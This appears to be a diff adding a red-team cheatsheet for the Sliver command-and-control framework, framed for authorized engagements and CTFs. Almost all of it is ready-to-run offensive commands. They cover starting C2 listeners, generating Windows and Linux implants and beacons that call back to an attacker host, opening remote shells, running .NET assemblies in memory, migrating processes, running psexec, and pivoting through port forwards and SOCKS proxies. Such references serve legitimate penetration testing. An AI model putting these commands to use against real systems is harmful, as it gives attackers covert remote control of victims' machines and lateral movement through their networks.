@@ -1,0 +1,49 @@
+% sliver, c2
+@ vars-common
+
+$ lhost: if [[ ! -z $attacker_ip ]]; then echo $attacker_ip; else ip -br -4 addr | awk '$1!="lo"{split($3,a,"/");print a[1]}'; fi
+$ port: echo '443 8443 80' | tr ' ' '\n'
+
+; Sliver C2 (authorized engagements / CTF). Start the server, generate an implant,
+; start a matching listener, deliver the implant, then interact.
+
+; ---- Server / client ----
+
+# start the Sliver server (interactive console)
+sliver
+
+# start the server as a daemon (then connect with sliver-client)
+sliver daemon
+
+# connect a client using an operator config
+sliver-client import <operator>.cfg && sliver-client
+
+; ---- In the sliver console ----
+; Listeners:
+;   mtls --lport <port>          https --lport <port>          http --lport <port>
+;   dns --domains <domain>       jobs            (list listeners)   jobs -k <id>
+;
+; Generate implants (run on attacker, then transfer — see file-transfer sheet):
+;   generate --mtls <lhost>:<port> --os windows --arch amd64 --format exe --save .
+;   generate --http <lhost>:<port> --os windows --format shellcode --save .
+;   generate beacon --mtls <lhost>:<port> --os windows --seconds 30 --jitter 10 --save .
+;   generate --mtls <lhost>:<port> --os linux --format elf --save .
+;   profiles new --mtls <lhost>:<port> --os windows --format exe win-mtls  (reusable)
+;   implants              (list built implants)
+;
+; Sessions / beacons:
+;   sessions          sessions -i <id>          use <id>
+;   beacons           beacons rm <id>
+;   info              (details of the active implant)
+;
+; Inside an implant (after `use`):
+;   pwd ls cd cat download <f> upload <f> rm mkdir
+;   execute -o <cmd>          shell          (interactive shell)
+;   getprivs whoami ps netstat ifconfig      screenshot
+;   portfwd add -b <lport> -r <ip>:<rport>   (pivot a port)
+;   socks5 start                             (SOCKS proxy over the implant)
+;   execute-assembly <dotnet.exe>            (run .NET in memory)
+;   psexec / interactive migrate <pid>
+;
+; Extensions / aliases:
+;   armory install all        (pull BOFs, .NET tools, etc.)
